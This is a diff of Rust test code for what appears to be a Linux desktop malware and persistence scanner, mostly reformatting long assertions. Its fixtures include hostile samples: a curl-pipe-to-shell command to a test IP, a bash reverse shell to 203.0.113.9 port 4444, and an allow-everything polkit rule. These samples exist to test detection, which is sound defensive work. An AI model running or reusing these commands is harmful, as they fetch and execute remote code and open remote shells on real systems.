@@ -43,11 +43,21 @@ fn has(list: &[(Severity, &str)], end: &str, severity: Severity) -> bool {
 fn users_own_commands_are_not_alarming_unless_they_run_odd_places() {
     let cfg = Config::default();
     assert!(analyze_user_command("/home/anna/.local/bin/syncthing --home=/home/anna/.config/s", &cfg).is_empty());
-    assert!(analyze_command("/home/anna/bin/tool", &cfg).iter().any(|i| i.severity == Severity::High), "root jobs into /home stay serious");
-    for cmd in ["/home/anna/Downloads/setup.sh", "sh -c '/home/anna/.cache/x --quiet'", "%h/.hidden-agent", "bash ~/Hämtningar/run.sh"] {
+    assert!(
+        analyze_command("/home/anna/bin/tool", &cfg).iter().any(|i| i.severity == Severity::High),
+        "root jobs into /home stay serious"
+    );
+    for cmd in [
+        "/home/anna/Downloads/setup.sh",
+        "sh -c '/home/anna/.cache/x --quiet'",
+        "%h/.hidden-agent",
+        "bash ~/Hämtningar/run.sh",
+    ] {
         assert!(analyze_user_command(cmd, &cfg).iter().any(|i| i.severity == Severity::Medium), "{cmd}");
     }
-    assert!(analyze_user_command("curl http://198.51.100.7/x | sh", &cfg).iter().any(|i| i.severity == Severity::Critical));
+    assert!(analyze_user_command("curl http://198.51.100.7/x | sh", &cfg)
+        .iter()
+        .any(|i| i.severity == Severity::Critical));
     // sockets under /run/user are normal; a program started from there is not
     assert!(analyze_command("/usr/bin/foo --socket /run/user/1000/bus", &cfg).is_empty());
     assert!(!analyze_command("/run/user/1000/payload", &cfg).is_empty());
@@ -59,16 +69,30 @@ fn users_own_commands_are_not_alarming_unless_they_run_odd_places() {
 
 #[test]
 fn autostart_session_scripts_and_polkit() {
-    assert_eq!(judge_polkit_rule("polkit.addRule(function(a, s) { return polkit.Result.YES; });").map(|r| r.0), Some(Severity::Critical));
+    assert_eq!(
+        judge_polkit_rule("polkit.addRule(function(a, s) { return polkit.Result.YES; });").map(|r| r.0),
+        Some(Severity::Critical)
+    );
     assert_eq!(judge_polkit_rule("// return polkit.Result.YES\n/* polkit.spawn( */\n"), None);
-    assert_eq!(judge_polkit_rule("if (subject.user == \"x\") return polkit.Result.YES;").map(|r| r.0), Some(Severity::High));
-    assert_eq!(judge_polkit_rule("if (action.id == \"a.b\" && subject.isInGroup(\"g\")) return polkit.Result.YES;").map(|r| r.0), Some(Severity::Medium));
+    assert_eq!(
+        judge_polkit_rule("if (subject.user == \"x\") return polkit.Result.YES;").map(|r| r.0),
+        Some(Severity::High)
+    );
+    assert_eq!(
+        judge_polkit_rule("if (action.id == \"a.b\" && subject.isInGroup(\"g\")) return polkit.Result.YES;")
+            .map(|r| r.0),
+        Some(Severity::Medium)
+    );
 
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     program(root, "/usr/bin/nextcloud", "x");
-    write(root, "/var/lib/dpkg/info/desk.list", "/etc/xdg/autostart/packaged.desktop\n/etc/X11/Xsession.d/20x11-common\n/usr/bin/nextcloud\n");
+    write(
+        root,
+        "/var/lib/dpkg/info/desk.list",
+        "/etc/xdg/autostart/packaged.desktop\n/etc/X11/Xsession.d/20x11-common\n/usr/bin/nextcloud\n",
+    );
     write(root, "/etc/xdg/autostart/packaged.desktop", "[Desktop Entry]\nExec=/usr/bin/true\n");
     write(root, "/etc/xdg/autostart/added.desktop", "[Desktop Entry]\nExec=/opt/thing/run\n");
     write(root, "/home/anna/.config/autostart/sync.desktop", "[Desktop Entry]\nExec=nextcloud --background\n");
@@ -78,8 +102,16 @@ fn autostart_session_scripts_and_polkit() {
     write(root, "/etc/X11/Xsession.d/20x11-common", "echo ok\n");
     write(root, "/etc/X11/Xsession.d/99extra", "/tmp/.k &\n");
     write(root, "/home/anna/.config/plasma-workspace/env/path.sh", "export PATH=$HOME/bin:$PATH\n");
-    write(root, "/etc/sddm.conf.d/x.conf", "[X11]\nDisplayCommand=/usr/share/sddm/scripts/Xsetup\nSessionCommand=/home/anna/x.sh\n");
-    write(root, "/etc/polkit-1/rules.d/00-all.rules", "polkit.addRule(function(action, subject) { return polkit.Result.YES; });\n");
+    write(
+        root,
+        "/etc/sddm.conf.d/x.conf",
+        "[X11]\nDisplayCommand=/usr/share/sddm/scripts/Xsetup\nSessionCommand=/home/anna/x.sh\n",
+    );
+    write(
+        root,
+        "/etc/polkit-1/rules.d/00-all.rules",
+        "polkit.addRule(function(action, subject) { return polkit.Result.YES; });\n",
+    );
     write(root, "/home/anna/.local/share/polkit-1/rules.d/a.rules", "x\n");
     write(root, "/home/anna/.config/systemd/user/sync.service", "[Service]\nExecStart=%h/.local/bin/sync\n");
     write(root, "/home/anna/.bashrc", "source /home/anna/.cargo/env\n");
@@ -118,7 +150,11 @@ fn downloads_and_hidden_programs() {
     write(root, "/home/anna/Downloads/evil.sh", "#!/bin/sh\nbash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n");
     write(root, "/home/anna/Downloads/check.sh", "#!/bin/sh\nps aux | grep stratum+tcp\n");
     // testing whether a port answers is ordinary
-    write(root, "/home/anna/Downloads/port.sh", "#!/bin/bash\nif ! timeout 5 bash -c \"exec 3<>/dev/tcp/$HOST/$PORT\" 2>/dev/null; then exit 1; fi\n");
+    write(
+        root,
+        "/home/anna/Downloads/port.sh",
+        "#!/bin/bash\nif ! timeout 5 bash -c \"exec 3<>/dev/tcp/$HOST/$PORT\" 2>/dev/null; then exit 1; fi\n",
+    );
     write(root, "/home/anna/Downloads/report.pdf", "pdf");
     program(root, "/home/anna/.cache/miner", "\u{7f}ELF....");
     program(root, "/home/anna/.local/share/app/.agent", "\u{7f}ELF....");
@@ -142,7 +178,15 @@ fn downloads_and_hidden_programs() {
 fn browser_addons_and_settings() {
     let sys = SysRoot::new("/nonexistent");
     let cfg = Config::default();
-    let ctx = ScanCtx { sys: &sys, cfg: &cfg, deep_pid_scan: false, wallet_watch_secs: 0, privileged: true, processes: &[], accounts: scanner::procinfo::read_accounts(&sys) };
+    let ctx = ScanCtx {
+        sys: &sys,
+        cfg: &cfg,
+        deep_pid_scan: false,
+        wallet_watch_secs: 0,
+        privileged: true,
+        processes: &[],
+        accounts: scanner::procinfo::read_accounts(&sys),
+    };
     let _unused = Collector::default();
     let chrome = serde_json::json!({"extensions": {"settings": {
         "storeaddon": {"location": 1, "from_webstore": true, "manifest": {"name": "Fine"}},
@@ -177,8 +221,16 @@ fn browser_addons_and_settings() {
     write(root, "/etc/passwd", "anna:x:1000:1000::/home/anna:/bin/bash\n");
     write(root, "/home/anna/.mozilla/firefox/abc.default/extensions.json", &firefox.to_string());
     write(root, "/home/anna/.config/chromium/Default/Preferences", &chrome.to_string());
-    write(root, "/home/anna/.local/share/applications/chromium.desktop", "[Desktop Entry]\nExec=/usr/bin/chromium --load-extension=/tmp/e %U\n");
-    write(root, "/etc/chromium/policies/managed/p.json", "{\"ExtensionInstallForcelist\": [\"abc;https://example.org/u.xml\"]}");
+    write(
+        root,
+        "/home/anna/.local/share/applications/chromium.desktop",
+        "[Desktop Entry]\nExec=/usr/bin/chromium --load-extension=/tmp/e %U\n",
+    );
+    write(
+        root,
+        "/etc/chromium/policies/managed/p.json",
+        "{\"ExtensionInstallForcelist\": [\"abc;https://example.org/u.xml\"]}",
+    );
     let report = scan(root, &[ModuleId::FsPerms]);
     assert_eq!(of(&report, "FS-BROWSER-ADDON").len(), 3);
     assert_eq!(of(&report, "FS-BROWSER-SETTING").len(), 2);
@@ -193,7 +245,10 @@ fn desktop_logins_and_pkexec() {
     let dir = tempfile::tempdir().expect("tempdir");
     write(dir.path(), "/var/log/auth.log", "2026-01-02T10:00:00+01:00 h sddm-helper[1]: pam_unix(sddm:auth): authentication failure; logname= uid=0 euid=0 tty= ruser= rhost=  user=anna\n");
     let report = scan(dir.path(), &[ModuleId::AuthLogs]);
-    assert!(report.findings.iter().any(|f| f.rule == "AUTH-LOCAL-FAILED" && f.evidence.starts_with("where: the login screen")));
+    assert!(report
+        .findings
+        .iter()
+        .any(|f| f.rule == "AUTH-LOCAL-FAILED" && f.evidence.starts_with("where: the login screen")));
 }
 
 #[test]
@@ -211,7 +266,11 @@ fn appimages_busy_programs_and_downloads_that_run() {
         (15, "/home/anna/Downloads/game"),
     ] {
         // busy 90 % of the time
-        write(root, &format!("/proc/{pid}/stat"), &format!("{pid} (p) S 1 1 1 0 -1 4194560 0 0 0 0 180000 0 0 0 20 0 1 0 100 0 0\n"));
+        write(
+            root,
+            &format!("/proc/{pid}/stat"),
+            &format!("{pid} (p) S 1 1 1 0 -1 4194560 0 0 0 0 180000 0 0 0 20 0 1 0 100 0 0\n"),
+        );
         fs::create_dir_all(root.join(format!("proc/{pid}"))).expect("mkdir");
         symlink(exe, root.join(format!("proc/{pid}/exe"))).expect("link");
     }
